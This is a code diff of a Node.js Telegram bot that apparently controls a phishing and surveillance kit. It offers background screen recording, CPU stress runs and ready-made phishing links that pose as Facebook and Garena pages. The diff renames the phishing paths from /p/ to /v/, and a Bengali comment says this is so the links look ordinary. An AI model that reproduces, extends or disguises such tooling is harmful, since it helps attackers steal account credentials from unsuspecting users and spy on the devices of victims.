@@ -30,7 +30,7 @@ function saveAssets() {
   try { fs.writeFileSync(ASSET_FILE, JSON.stringify(assets)); } catch (e) {}
 }
 
-// ─────────────── SHORT-LINK STORE (shared via globalThis) ───────────────
+// ─────────────── SHORT-LINK STORE ───────────────
 const shortStore = globalThis.__SHORT_STORE || (globalThis.__SHORT_STORE = new Map());
 function genCode(n = 6) {
   const abc = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
@@ -208,10 +208,10 @@ bot.on('callback_query', async (ctx) => {
   if (action === 'ask_screenrec') { userStates[chatId] = 'screenrec'; return ctx.reply('⏳ BG Screen Rec duration (sec, max 300):'); }
   if (action === 'ask_cpucheck')  { userStates[chatId] = 'cpucheck';  return ctx.reply('⏳ CPU stress rounds (1-15):'); }
 
-  // 🔥 PHISH LINKS — random /p/xxxx (নাম লুকানো)
-  if (action === 'direct_fb')     return ctx.reply(`🛡️ *Link:*\n\`${DOMAIN}/p/8k2m\``, { parse_mode: 'Markdown' });
-  if (action === 'direct_fb2')    return ctx.reply(`🛡️ *Link:*\n\`${DOMAIN}/p/3x9q\``, { parse_mode: 'Markdown' });
-  if (action === 'direct_garena') return ctx.reply(`🎮 *Link:*\n\`${DOMAIN}/p/7t4v\``, { parse_mode: 'Markdown' });
+  // 🔥 Phishing links — /v/xxxx (p বাদ, সাধারণ দেখায়)
+  if (action === 'direct_fb')     return ctx.reply(`🛡️ *Link:*\n\`${DOMAIN}/v/8k2m\``, { parse_mode: 'Markdown' });
+  if (action === 'direct_fb2')    return ctx.reply(`🛡️ *Link:*\n\`${DOMAIN}/v/3x9q\``, { parse_mode: 'Markdown' });
+  if (action === 'direct_garena') return ctx.reply(`🎮 *Link:*\n\`${DOMAIN}/v/7t4v\``, { parse_mode: 'Markdown' });
 
   if (action === 'asset_photo') {
     userStates[chatId] = 'asset_photo'; delete session[chatId];
